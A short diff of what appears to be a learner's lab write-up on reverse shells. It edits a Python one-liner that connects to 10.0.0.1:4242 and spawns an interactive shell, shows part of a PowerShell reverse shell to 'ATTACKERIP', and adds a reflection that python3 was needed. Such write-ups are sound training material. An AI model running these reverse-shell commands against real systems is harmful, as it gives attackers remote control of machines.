@@ -15,5 +15,8 @@ powershell -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKERIP',AT
 * For use with Linux, replace the ip and port need to match the netcat's
 
 ```bash
-python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",4242));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",4242));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
 ```
+
+## Reflections
+* What stood me up was the Python reverse shell. It  proved to be quite finicky with the formatting and needed to be `python3` in order to execute 
